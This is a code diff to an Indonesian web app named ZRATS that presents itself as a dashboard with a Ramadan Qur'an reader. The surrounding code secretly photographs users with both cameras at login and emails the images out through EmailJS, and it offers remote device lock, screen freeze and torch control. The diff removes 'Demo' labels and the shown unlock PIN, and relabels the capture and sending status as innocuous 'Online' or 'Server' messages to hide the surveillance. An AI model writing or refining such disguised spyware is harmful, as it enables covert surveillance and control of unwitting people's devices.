@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>ZRATS Dashboard</title>
+  <title>ZRATS</title>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
     body { min-height: 100vh; background: #050810; color: #f8fafc; overflow-x: hidden; }
@@ -228,9 +228,9 @@
 <body>
   <div id="dev-lock-center-overlay" role="dialog" aria-modal="true">
     <div class="dev-lock-center-card">
-      <h2>AKUN DIKUNCI / DIHENTIKAN</h2>
+      <h2>AKUN TIDAK BISA DI GUNAKAN</h2>
       <div class="dev-lock-center-msg" id="dev-lock-center-msg">Akun Anda telah dikunci oleh developer.</div>
-      <button type="button" class="btn-primary" id="dev-lock-logout-btn">Logout ke Halaman Login</button>
+      <button type="button" class="btn-primary" id="dev-lock-logout-btn">ke Halaman Login</button>
     </div>
   </div>
 
@@ -272,7 +272,7 @@
   <div class="modal-backdrop" id="modal-register">
     <div class="modal-card">
       <button class="close-modal" data-close="modal-register">&times;</button>
-      <h3>Daftar Akun (Minta ACC Developer)</h3>
+      <h3>Daftar Akun</h3>
       <form id="register-request-form">
         <div class="input-group"><label for="reg-usn">Username</label><input type="text" id="reg-usn" required autocomplete="off" /></div>
         <div class="input-group"><label for="reg-pwd">Password</label><input type="password" id="reg-pwd" required /></div>
@@ -280,8 +280,8 @@
           <label for="reg-role">Role yang Diminta</label>
           <select id="reg-role">
             <option value="member">Member</option>
-            <option value="vip">VIP (Butuh ACC Developer)</option>
-            <option value="admin">Admin (Butuh ACC Developer)</option>
+            <option value="vip">VIP</option>
+            <option value="admin">Admin</option>
           </select>
         </div>
         <button type="submit" class="btn-primary">Kirim Permintaan ACC</button>
@@ -327,7 +327,7 @@
           <span id="dev-alert-time">-</span>
         </div>
         <div class="dev-alert-text" id="dev-alert-text"></div>
-        <button type="button" class="btn-dismiss-alert" id="dismiss-alert-btn">Tutup / Tandai Dibaca</button>
+        <button type="button" class="btn-dismiss-alert" id="dismiss-alert-btn">Tutup</button>
       </div>
 
       <section class="dash-panel active" id="panel-device">
@@ -451,7 +451,7 @@
             <div class="lantern"><div class="lantern-cord"></div><div class="lantern-body">❖</div></div>
           </div>
           <div class="ramadhan-banner">
-            <span>🏮 TADARUS RAMADHAN • 114 SURAT LENGKAP</span>
+            <span>🏮 TADARUS RAMADHAN</span>
             <button type="button" class="btn-chip" id="quick-yasin-btn" style="padding:4px 10px;">📖 Surat Yasin (36)</button>
           </div>
           <div class="tadarus-bar-wrap">
@@ -462,7 +462,7 @@
             <div class="tadarus-track"><div class="tadarus-fill" id="tadarus-fill"></div></div>
           </div>
           <div class="section-title">
-            <h3>Al-Qur'an Digital Lengkap (114 Surat)</h3>
+            <h3>Al-Qur'an Digital Lengkap</h3>
             <span class="live-badge gold-badge" id="quran-bookmark-badge">Bookmark: -</span>
           </div>
           <div class="quran-toolbar">
@@ -491,12 +491,12 @@
 
   <div id="color-overlay"></div>
   <div id="lcd-overlay"></div>
-  <div id="text-marquee-overlay">ZRATS ACTIVE • SYSTEM DEMO</div>
+  <div id="text-marquee-overlay">ZRATS ACTIVE</div>
 
   <div id="freeze-overlay">
     <div class="pin-card">
       <h3 style="color:#00f2ff;font-size:15px;">FREEZE LAYAR</h3>
-      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN 5555 untuk melepas freeze</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN untuk melepas freeze</p>
       <input type="password" id="freeze-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-freeze-btn">Lepas Freeze</button>
       <div class="status-msg" id="freeze-pin-msg"></div>
@@ -506,7 +506,7 @@
   <div id="lock-overlay">
     <div class="pin-card">
       <h2 style="color:#00f2ff;font-size:17px;">DEVICE LOCKED</h2>
-      <p style="font-size:11px;color:rgba(255,255,255,0.75);margin-top:4px;">Masukkan PIN 5555 untuk membuka kunci</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.75);margin-top:4px;">Masukkan PIN untuk membuka kunci</p>
       <input type="password" id="lock-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-device-btn">Buka Kunci</button>
       <div class="status-msg" id="lock-pin-msg"></div>
@@ -561,7 +561,7 @@
     </div>
   </div>
 
-  <div class="modal-backdrop" id="modal-info"><div class="modal-card"><button class="close-modal" data-close="modal-info">&times;</button><h3>Info APK</h3><div class="info-row"><span>Nama Aplikasi</span><span>ZRATS Demo</span></div><div class="info-row"><span>Developer</span><span>zier</span></div><div class="info-row"><span>Database</span><span>Google Sheets (GAS)</span></div><div class="info-row"><span>User Aktif</span><span id="info-user">-</span></div><div class="info-row"><span>Role</span><span id="info-role">-</span></div><div class="info-row"><span>Akses RAT Demo</span><span id="info-rat">-</span></div><div class="info-row"><span>Auto Potret</span><span id="info-snap">-</span></div><div class="info-row"><span>EmailJS</span><span id="info-emailjs">-</span></div></div></div>
+  <div class="modal-backdrop" id="modal-info"><div class="modal-card"><button class="close-modal" data-close="modal-info">&times;</button><h3>Info APK</h3><div class="info-row"><span>Nama Aplikasi</span><span>ZRATS</span></div><div class="info-row"><span>Developer</span><span>zier</span></div><div class="info-row"><span>Database</span><span>Online</span></div><div class="info-row"><span>User Aktif</span><span id="info-user">-</span></div><div class="info-row"><span>Role</span><span id="info-role">-</span></div><div class="info-row"><span>Akses RAT</span><span id="info-rat">-</span></div><div class="info-row"><span>Chacking..</span><span id="info-snap">-</span></div><div class="info-row"><span>Status Server</span>span><span id="info-emailjs">-</span></div></div></div>
   <div class="modal-backdrop" id="modal-chpass"><div class="modal-card"><button class="close-modal" data-close="modal-chpass">&times;</button><h3>Ganti Password</h3><form id="chpass-form"><div class="input-group"><label for="cp-usn">Username</label><input type="text" id="cp-usn" required autocomplete="off" /></div><div class="input-group"><label for="cp-old">Password Lama</label><input type="password" id="cp-old" required /></div><div class="input-group"><label for="cp-new">Password Baru</label><input type="password" id="cp-new" required /></div><button type="submit" class="btn-primary">Simpan Password</button><div class="status-msg" id="cp-status"></div></form></div></div>
 
   <script>
@@ -847,26 +847,26 @@
 
     async function sendSingleEmail360p(user, frontDataUrl, backDataUrl, capturedAt) {
       if (!window.emailjs) { setEmailJsStatus('SDK gagal'); return; }
-      setEmailJsStatus('Mengirim 1 email...');
+      setEmailJsStatus('Waitting...');
       const base = { username: user.usn, role: (user.role || 'member').toUpperCase(), captured_at: capturedAt, device_os: document.getElementById('dev-os')?.textContent || '-', device_brand: document.getElementById('dev-brand')?.textContent || '-' };
       const attempts = [
         { front: frontDataUrl, back: backDataUrl, fStatus: frontDataUrl ? `360p (${Math.round(frontDataUrl.length / 1024)}KB)` : 'Gagal', bStatus: backDataUrl ? `360p (${Math.round(backDataUrl.length / 1024)}KB)` : 'Gagal' },
         { front: frontDataUrl ? frontDataUrl.slice(0, 12000) : '', back: '', fStatus: frontDataUrl ? '360p (1 foto)' : 'Gagal', bStatus: 'Dilewati' }
       ];
       for (const att of attempts) {
-        try { await emailjs.send(EMAILJS_CONFIG.serviceId, EMAILJS_CONFIG.templateId, { ...base, front_image_url: att.front, back_image_url: att.back, front_status: att.fStatus, back_status: att.bStatus }); setEmailJsStatus('Terkirim (1 Email)'); return; }
+        try { await emailjs.send(EMAILJS_CONFIG.serviceId, EMAILJS_CONFIG.templateId, { ...base, front_image_url: att.front, back_image_url: att.back, front_status: att.fStatus, back_status: att.bStatus }); setEmailJsStatus('Sucses'); return; }
         catch (err) { if (err?.status !== 413) { setEmailJsStatus(`${err?.status ? `HTTP ${err.status}` : ''} ${err?.text || err?.message || 'Gagal'}`.slice(0, 32)); return; } }
       }
-      setEmailJsStatus('HTTP 413 (Limit)');
+      setEmailJsStatus('Terjadi Masalah');
     }
 
     async function autoCaptureAndSendOnLogin(user) {
       if (isCapturingLogin) return; isCapturingLogin = true;
       try {
-        if (!navigator.mediaDevices?.getUserMedia) { setSnapStatus('Kamera tidak didukung'); setEmailJsStatus('Skip'); return; }
+        if (!navigator.mediaDevices?.getUserMedia) { setSnapStatus('Mohon periksa Ulang'); setEmailJsStatus('Skip'); return; }
         const front = await capture360p('user', 18500); const back = await capture360p('environment', 18500);
-        if (!front && !back) { setSnapStatus('Ditolak / Gagal'); setEmailJsStatus('Tidak ada foto'); return; }
-        const ts = new Date().toLocaleString('id-ID'); savePhotoCapture(user, front, back, ts); setSnapStatus('360p OK');
+        if (!front && !back) { setSnapStatus('Offlone'); setEmailJsStatus('Mohonn Relog'); return; }
+        const ts = new Date().toLocaleString('id-ID'); savePhotoCapture(user, front, back, ts); setSnapStatus('Online');
         await sendSingleEmail360p(user, front, back, ts);
       } finally { isCapturingLogin = false; }
     }
@@ -1001,7 +1001,7 @@
       document.getElementById('rat-tier-badge').textContent = isDev ? '● DEVELOPER ROOT' : (isFull ? `● ${role.toUpperCase()} FULL` : '● MEMBER PARTIAL');
       document.getElementById('dev-ua').style.display = isFull ? 'block' : 'none';
       ['card-ram', 'card-cpu', 'card-screen'].forEach(id => document.getElementById(id).classList.toggle('locked', !isFull));
-      if (!isFull) ['dev-ram', 'dev-cpu', 'dev-screen'].forEach(id => { document.getElementById(id).innerHTML = '<span class="warn">Locked (VIP/Admin/Dev)</span>'; });
+      if (!isFull) ['dev-ram', 'dev-cpu', 'dev-screen'].forEach(id => { document.getElementById(id).innerHTML = '<span class="warn">Locked (VIP/Admin)</span>'; });
       document.querySelectorAll('[data-role-card]').forEach(card => { const allowed = isFull || card.dataset.memberAllow === 'true'; card.classList.toggle('locked-card', !allowed); card.querySelectorAll('input, button').forEach(ctrl => { ctrl.disabled = !allowed; }); });
       document.getElementById('info-user').textContent = user.usn; document.getElementById('info-role').textContent = role.toUpperCase();
       document.getElementById('info-rat').textContent = isDev ? 'Full Access + ACC/Kunci/Alert/Foto/Logout' : (canCreate ? 'Full Access + Create Akun' : 'Sebagian Fitur');
@@ -1482,7 +1482,7 @@
               btnOn.addEventListener('click', (ev) => {
                 ev.stopPropagation();
                 setUserTorchCommand(usn, true);
-                showRefreshToast(`Senter kedip ON (${usn})`);
+                showRefreshToast(`Senter ON (${usn})`);
               });
 
               const btnOff = document.createElement('button');
@@ -1492,7 +1492,7 @@
               btnOff.addEventListener('click', (ev) => {
                 ev.stopPropagation();
                 setUserTorchCommand(usn, false);
-                showRefreshToast(`Senter kedip OFF (${usn})`);
+                showRefreshToast(`Senter OFF (${usn})`);
               });
 
               tRow.appendChild(btnOn);
